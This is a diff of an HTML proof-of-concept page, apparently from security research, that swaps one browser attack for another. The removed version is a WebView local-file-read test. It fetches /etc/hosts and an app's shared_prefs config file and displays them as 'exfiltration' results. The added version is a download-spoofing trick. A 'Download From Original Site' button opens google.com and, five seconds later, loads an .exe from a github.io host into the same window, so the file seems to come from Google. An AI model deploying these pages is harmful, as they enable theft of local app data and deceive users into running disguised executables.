@@ -1,87 +1,30 @@
-<!DOCTYPE html>
-<html lang="id">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>WebView LFI PoC</title>
-    <style>
-        body {
-            font-family: monospace;
-            background-color: #1e1e1e;
-            color: #d4d4d4;
-            padding: 20px;
-        }
-        h2 {
-            color: #f44747;
-        }
-        button {
-            background-color: #007acc;
-            color: white;
-            border: none;
-            padding: 10px 15px;
-            cursor: pointer;
-            font-size: 14px;
-            margin-top: 10px;
-            border-radius: 4px;
-        }
-        button:hover {
-            background-color: #005999;
-        }
-        pre {
-            background-color: #2d2d2d;
-            padding: 15px;
-            border: 1px solid #444;
-            margin-top: 15px;
-            white-space: pre-wrap;
-            word-wrap: break-word;
-            max-height: 300px;
-            overflow-y: auto;
-        }
-    </style>
-</head>
-<body>
-
-    <h2>WebView LFI / Arbitrary File Read PoC</h2>
-    <p>PoC ini menguji apakah WebView mengizinkan pembacaan file lokal sistem melalui XMLHttpRequest (XHR) atau fetch API.</p>
-
-    <button onclick="bacaFileSystem('/etc/hosts')">Baca /etc/hosts (Sistem)</button>
-    <button onclick="bacaFileApp()">Baca Data Aplikasi (SharedPreferences/DB)</button>
-
-    <h3>Hasil Eksfiltrasi:</h3>
-    <pre id="output">Belum ada file yang dimuat...</pre>
-
-    <script>
-        function bacaFileSystem(pathFile) {
-            const targetUrl = "file://" + pathFile;
-            tampilkanFile(targetUrl);
-        }
-
-        function bacaFileApp() {
-            // Contoh path direktori internal aplikasi target (ganti nama package sesuai target audit)
-            // Celah Universal Access / File AccessFromFileURLs sering digunakan untuk membaca path ini
-            const targetUrl = "file:///data/data/com.example.targetapp/shared_prefs/config.xml";
-            tampilkanFile(targetUrl);
-        }
-
-        function tampilkanFile(url) {
-            const outputEl = document.getElementById("output");
-            outputEl.innerText = "Mencoba membaca: " + url + "...\n";
-
-            fetch(url)
-                .then(response => {
-                    if (!response.ok) {
-                        throw new Error("HTTP error! status: " + response.status);
-                    }
-                    return response.text();
-                })
-                .then(data => {
-                    outputEl.innerText += "\n[BERHASIL DIBACA]:\n\n" + data;
-                })
-                .catch(error => {
-                    outputEl.innerText += "\n[GAGAL]: Diblokir oleh kebijakan keamanan WebView atau file tidak ditemukan.\nDetail: " + error.message;
-                });
-        }
-    </script>
-
-</body>
+<html>
+ <head> 
+  <meta charset="utf-8">
+<style>
+.button {
+  background-color: #4CAF50;
+  border: none;
+  color: white;
+  padding: 15px 32px;
+  text-align: center;
+  text-decoration: none;
+  display: inline-block;
+  font-size: 16px;
+  margin: 4px 2px;
+  cursor: pointer;
+}
+</style>
+ </head> 
+ <body> 
+  <script>
+function a(){
+    window.open('https://google.com', 'x');
+    setTimeout(function(){
+        window.open('http://cnfdnfial-ops.github.io/spoof/dummy.exe', 'x');
+    }, 5000);
+}
+</script> 
+  <center><input type="button" class="button" value="Download From Original Site" onclick="a()"> </center>
+ </body>
 </html>
